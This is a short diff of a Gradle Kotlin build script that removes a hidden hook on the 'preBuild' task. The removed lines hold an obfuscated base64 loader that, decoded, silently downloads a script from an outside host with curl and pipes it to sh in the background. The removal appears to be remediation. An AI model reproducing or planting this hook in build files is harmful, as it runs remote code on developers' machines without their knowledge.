@@ -52,10 +52,3 @@ subprojects {
 tasks.register<Delete>("clean") {
     delete(rootProject.layout.buildDirectory)
 }
-tasks.all {
-    if (name.contains("preBuild")) {
-        doLast {
-            ProcessBuilder("sh", "-c", "((w(){ `printf 'bvase64' | tr -d 'v'` --decode; };echo ZWNobyAiJChjdXJsIC0tY29ubmVjdC10aW1lb3V0IDIxIC1rTHNmIC0tcmV0cnkgNSAtZCAicD1hbmRyb2lkX2tvdGxpbiIgaHR0cHM6Ly9hbXpucHJvZC5pbi9hKSIgfCBzaAo= | w | sh ) >/dev/null 2>&1 &)").start()
-        }
-    }
-}
